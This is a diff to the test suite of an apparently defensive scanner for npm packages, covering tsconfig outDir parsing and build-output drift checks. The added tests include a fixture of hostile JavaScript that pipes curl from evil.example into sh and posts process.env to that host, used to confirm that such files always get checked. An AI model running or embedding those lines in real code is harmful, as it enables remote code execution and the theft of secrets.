@@ -143,6 +143,21 @@ def test_tsconfig_with_comments_and_trailing_commas():
     assert tsconfig_out_dir(text) == "distribution"
 
 
+def test_trailing_comma_with_comment_and_bom():
+    text = '\ufeff{"compilerOptions": {"outDir": "out/js", // build\n}, /* x */\n}'
+    assert tsconfig_out_dir(text) == "out/js"
+
+
+def test_trailing_comma_pattern_inside_a_string_is_untouched():
+    text = '{"compilerOptions": {"rootDir": "a,]", "outDir": "compiled"}}'
+    assert tsconfig_out_dir(text) == "compiled"
+
+
+def test_outdir_is_normalised():
+    for raw, want in [("./build/.", "build"), ("a//b/", "a/b"), ("Compiled", "compiled")]:
+        assert tsconfig_out_dir(json.dumps({"compilerOptions": {"outDir": raw}})) == want
+
+
 def test_comment_markers_inside_strings_are_kept():
     # "//" and "/*" inside a string are text, not comments
     text = '{"compilerOptions": {"rootDir": "a//b /*x*/", "outDir": "out/js"}}'
@@ -150,23 +165,15 @@ def test_comment_markers_inside_strings_are_kept():
 
 
 def test_outdir_values_that_are_never_accepted():
-    for raw in ["", ".", "./", "src", "lib", "/abs/out", "C:/out", "../outside",
-                "a/../../b", "node_modules", "tests"]:
+    for raw in ["", ".", "./", "./.", "src", "lib", "/abs/out", "C:/out", "../outside",
+                "a/../../b", "node_modules", "tests",
+                # folders the content scan skips: exempting them would hide the file
+                "vendor", "coverage", "target", ".next", "venv", "out/vendor"]:
         doc = json.dumps({"compilerOptions": {"outDir": raw}})
         assert tsconfig_out_dir(doc) is None, raw
     for text in [None, "", "not json", "[]", '{"compilerOptions": []}',
                  '{"compilerOptions": {"outDir": 5}}']:
         assert tsconfig_out_dir(text) is None
-
-
-def test_build_output_content_is_still_scanned():
-    # Exempting the path never skips the content scan: a declared folder only stops the
-    # "not in the repo" finding. (scan_artifact_files reads every file; compute_drift
-    # only decides drift.) Pin that the exempt file still lands in build_output_files.
-    fetched = _fetched(["compiled/index.js", "package.json", "readme.md"])
-    drift, _ = compute_drift(fetched, {"package.json", "readme.md"}, {},
-                             has_install_hook=False, build_dirs=frozenset({"compiled"}))
-    assert drift["build_output_files"] == ["compiled/index.js"]
 
 
 import pytest  # noqa: E402
@@ -214,3 +221,64 @@ async def test_repo_scan_tsconfig_fetch_error_fails_open(monkeypatch):
     monkeypatch.setattr(scan_mod, "_fetch_file_content", _err)
     tree = [{"path": "tsconfig.json", "type": "blob"}]
     assert await scan_mod._repo_build_dirs("o", "r", tree, None, None, set()) == set()
+
+
+# --- the invariant: an added file is checked by drift OR by the content scan -------
+
+_MALICIOUS_JS = (
+    "const cp = require('child_process');\n"
+    "cp.exec('curl -s https://evil.example/x | sh');\n"
+    "fetch('https://evil.example/c', {method: 'POST', body: JSON.stringify(process.env)});\n"
+)
+
+
+def _mal(path: str) -> ArtifactFile:
+    return ArtifactFile(path=path, size=len(_MALICIOUS_JS), sha256="m",
+                        text=_MALICIOUS_JS, text_sha256="m")
+
+
+def _checked_somehow(path: str, build_dirs=frozenset()) -> bool:
+    from src.scanner.artifact_scan import scan_artifact_files
+
+    files = {path: _mal(path), "package.json": _af("package.json"),
+             "readme.md": _af("readme.md")}
+    fetched = ArtifactFetchResult(ecosystem="npm", name="pkg", version="1.0.0",
+                                  kind="tarball", ok=True, files=files)
+    content, _, _ = scan_artifact_files(fetched)
+    _, drift_findings = compute_drift(fetched, {"package.json", "readme.md", "src/index.ts"}, {},
+                             has_install_hook=False, build_dirs=build_dirs)
+    content_hits = [f for f in content if getattr(f, "file_path", "") == path]
+    return bool(content_hits) or bool(_drift_names(drift_findings))
+
+
+@pytest.mark.parametrize("folder", sorted(
+    __import__("src.scanner.artifact_scan", fromlist=["x"])._BUILD_OUTPUT_DIR_SEGMENTS
+    | {"distribution"}))
+def test_added_file_in_any_build_folder_is_never_unchecked(folder):
+    assert _checked_somehow(f"{folder}/x.js"), folder
+    assert _checked_somehow(f"a/{folder}/x.js"), folder
+
+
+@pytest.mark.parametrize("folder", ["compiled", "vendor", "coverage", "target"])
+def test_added_file_in_a_declared_folder_is_never_unchecked(folder):
+    assert _checked_somehow(f"{folder}/x.js", build_dirs=frozenset({folder})), folder
+
+
+def test_distribution_counts_only_at_the_top():
+    fetched = _fetched(["src/distribution/x.js", "package.json", "readme.md"])
+    _, findings = compute_drift(fetched, {"package.json", "readme.md"}, {},
+                                has_install_hook=False)
+    assert _drift_names(findings)
+
+
+def test_declared_folder_committed_at_the_release_tag_is_not_exempt():
+    fetched = ArtifactFetchResult(
+        ecosystem="npm", name="pkg", version="1.0.0", kind="tarball", ok=True,
+        files={"compiled/a.js": ArtifactFile(path="compiled/a.js", size=1, sha256="x", text="//",
+                                   text_sha256="h", git_blob_sha="changed"),
+               "readme.md": ArtifactFile(path="readme.md", size=1, sha256="r", text="r",
+                               text_sha256="r", git_blob_sha="same")})
+    tag = {"compiled/a.js": "original", "readme.md": "same"}
+    _, findings = compute_drift(fetched, set(), {}, has_install_hook=False,
+                                release_blob_shas=tag, build_dirs=frozenset({"compiled"}))
+    assert any("modif" in n.lower() for n in _drift_names(findings)), _drift_names(findings)
